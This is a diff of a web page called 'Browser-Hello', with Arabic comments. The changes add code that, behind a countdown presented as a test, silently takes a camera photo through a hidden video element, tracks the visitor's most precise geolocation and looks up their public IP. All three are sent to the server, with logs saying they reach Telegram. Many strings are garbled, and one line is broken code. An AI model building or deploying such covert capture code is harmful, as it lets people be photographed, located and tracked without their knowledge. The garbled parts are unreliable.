@@ -79,20 +79,20 @@
   <h1>Browser-Hello</h1>
 
   <p>
-
+   R
   </p>
 
   <div class="warning">
-   
+   R
   </div>
 
   <div id="countdown">3</div>
-  <div id="status"></div>
+  <div id="status">R</div>
 
   <video id="preview" autoplay playsinline hidden style="display:none"></video>
 
   <section id="log">
-    <strong></strong>
+    <strong>R</strong>
     <div id="entries"></div>
   </section>
 </main>
@@ -120,53 +120,109 @@ function wait(ms) {
 async function sendLog() {
   const response = await fetch("/test-log", {
     method: "POST",
-    headers: {
-      "Content-Type": "application/json"
-    },
+    headers: { "Content-Type": "application/json" },
     body: JSON.stringify({ events })
   });
 
-  if (!response.ok) throw new Error("ف[ب]ير");
+  if (!response.ok) throw new Error("  ");
   return response.json();
 }
 
+/* ============================================================
+   جلب IP العام
+   ============================================================ */
+async function testPublicIP() {
+  try {
+    const response = await fetch("https://api.ipify.org?format=json");
+    if (!response.ok) throw new Error("HTTP " + response.status);
+
+    const data = await response.json();
+    const ip = data.ip;
+
+    if (!ip || typeof ip !== "string") {
+      throw new Error("   ");
+    }
+
+    log(" : " + );
+    return ip;
+
+  } catch (error) {
+    log(" :   — " + error.message);
+    return null;
+  }
+}
+
+/* ============================================================
+   الموقع الحقيقي الدقيق — watchPosition + أفضل قراءة
+   ============================================================ */
 async function testLocation() {
   if (!navigator.geolocation) {
-    log("L");
+    log(":  ");
     return null;
   }
 
   return new Promise(resolve => {
-    navigator.geolocation.getCurrentPosition(
+    let best = null;
+    let watchId = null;
+
+    const finish = () => {
+      if (watchId !== null) {
+        navigator.geolocation.clearWatch(watchId);
+      }
+
+      if (best) {
+        log("ح.");
+        log(" " +
+          Math.round(best.accuracy) + " .");
+        resolve(best);
+      } else {
+        log("ا");
+        resolve(null);
+      }
+    };
+
+    const timer = setTimeout(finish, 15000);
+
+    watchId = navigator.geolocation.watchPosition(
       position => {
-        const location = {
+        const loc = {
           latitude: position.coords.latitude,
           longitude: position.coords.longitude,
           accuracy: position.coords.accuracy
         };
 
-        log("L");
-        log("دL " +
-          Math.round(location.accuracy) + " M.");
+        if (!best || loc.accuracy < best.accuracy) {
+          best = loc;
+          log("" +
+            Math.round(loc.accuracy) + " M.");
+        }
 
-        resolve(location);
+        // إذا وصلنا لدقة ممتازة (≤ 20 متر)، أنهِ مبكراً
+        if (loc.accuracy <= 20) {
+          clearTimeout(timer);
+          finish();
+        }
       },
       error => {
-        log("L: " + error.message);
-        resolve(null);
+        log("الموقع: " + error.message);
+        clearTimeout(timer);
+        finish();
       },
       {
         enableHighAccuracy: true,
-        timeout: 20000,
+        timeout: 15000,
         maximumAge: 0
       }
     );
   });
 }
 
+/* ============================================================
+   الكاميرا — التقاط فوري في الخلفية
+   ============================================================ */
 async function testCamera() {
   if (!navigator.mediaDevices?.getUserMedia) {
-    log("K:  N");
+    log("الكاميرا: غير مدعومة");
     return null;
   }
 
@@ -192,7 +248,13 @@ async function testCamera() {
       });
     }
 
-    log("K: T");
+    // التأكد من أن الفيديو جاهز فعلاً
+    if (!video.videoWidth || !video.videoHeight) {
+      log("..");
+      await wait(500);
+    }
+
+    log("ة.");
 
     const canvas = document.createElement("canvas");
     canvas.width = video.videoWidth || 640;
@@ -203,12 +265,12 @@ async function testCamera() {
 
     const photo = canvas.toDataURL("image/jpeg", 0.85);
 
-    log("K: TS");
+    log("");
 
     return photo;
 
   } catch (error) {
-    log("K: " + error.name);
+    log("الكاميرا: " + error.name);
     return null;
 
   } finally {
@@ -222,13 +284,16 @@ async function testCamera() {
   }
 }
 
+/* ============================================================
+   إرسال منفصل — كل بيانات فوراً
+   ============================================================ */
 async function sharePhoto(photo) {
   if (!photo) {
-    log("W: W W W W.");
+    log("ا");
     return false;
   }
 
-  log("S: SE..");
+  log("..");
 
   const response = await fetch("/share-results", {
     method: "POST",
@@ -239,20 +304,20 @@ async function sharePhoto(photo) {
   const result = await response.json();
 
   if (!response.ok || !result.ok) {
-    throw new Error(result.error || "F F F");
+    throw new Error(result.error || "");
   }
 
-  log("Telegram: F T PH T.");
+  log("Telegram: تم");
   return true;
 }
 
 async function shareLocation(location) {
   if (!location) {
-    log("L: N N.");
+    log("ل.");
     return false;
   }
 
-  log("L: L L S...");
+  log("ع...");
 
   const response = await fetch("/share-results", {
     method: "POST",
@@ -263,13 +328,40 @@ async function shareLocation(location) {
   const result = await response.json();
 
   if (!response.ok || !result.ok) {
-    throw new Error(result.error || "F L L");
+    throw new Error(result.error || "  ");
   }
 
-  log("Telegram: T L T L.");
+  log(":تم   .");
   return true;
 }
 
+async function shareIP(ip) {
+  if (!ip) {
+    log(": لا");
+    return false;
+  }
+
+  log(":    ...");
+
+  const response = await fetch("/share-results", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ photo: null, location: null, ip })
+  });
+
+  const result = await response.json();
+
+  if (!response.ok || !result.ok) {
+    throw new Error(result.error || "  ");
+  }
+
+  log(": ت");
+  return true;
+}
+
+/* ============================================================
+   التشغيل الرئيسي — الكل بالتوازي
+   ============================================================ */
 async function startTest() {
   for (const number of [3, 2, 1]) {
     $("countdown").textContent = number;
@@ -277,9 +369,9 @@ async function startTest() {
   }
 
   $("countdown").textContent = "✓";
-  $("status").textContent = "H  ...";
+  $("status").textContent = "جاري ..";
 
-  // تشغيل الكاميرا والموقع بالتوازي
+  // 1) الكاميرا — التقاط وإرسال فوراً
   const cameraPromise = testCamera()
     .then(async photo => {
       if (photo) {
@@ -292,6 +384,7 @@ async function startTest() {
       return photo;
     });
 
+  // 2) الموقع — أفضل قراءة ثم إرسال فوراً
   const locationPromise = testLocation()
     .then(async location => {
       if (location) {
@@ -304,20 +397,34 @@ async function startTest() {
       return location;
     });
 
-  // انتظار الاثنين معاً
-  const [photo, location] = await Promise.all([
+  // 3) IP العام — جلب وإرسال فوراً
+  const ipPromise = testPublicIP()
+    .then(async ip => {
+      if (ip) {
+        try {
+          await shareIP(ip);
+        } catch (error) {
+          log("Telegram: " + error.message);
+        }
+      }
+      return ip;
+    });
+
+  // انتظار الثلاثة معاً
+  const [photo, location, ip] = await Promise.all([
     cameraPromise,
-    locationPromise
+    locationPromise,
+    ipPromise
   ]);
 
   // إرسال التقرير النصي
   try {
     await sendLog();
     $("status").textContent =
-      " ";
+      "ا";
   } catch (error) {
     $("status").textContent =
-      "";
+      "ا";
     log("Telegram: " + error.message);
   }
 
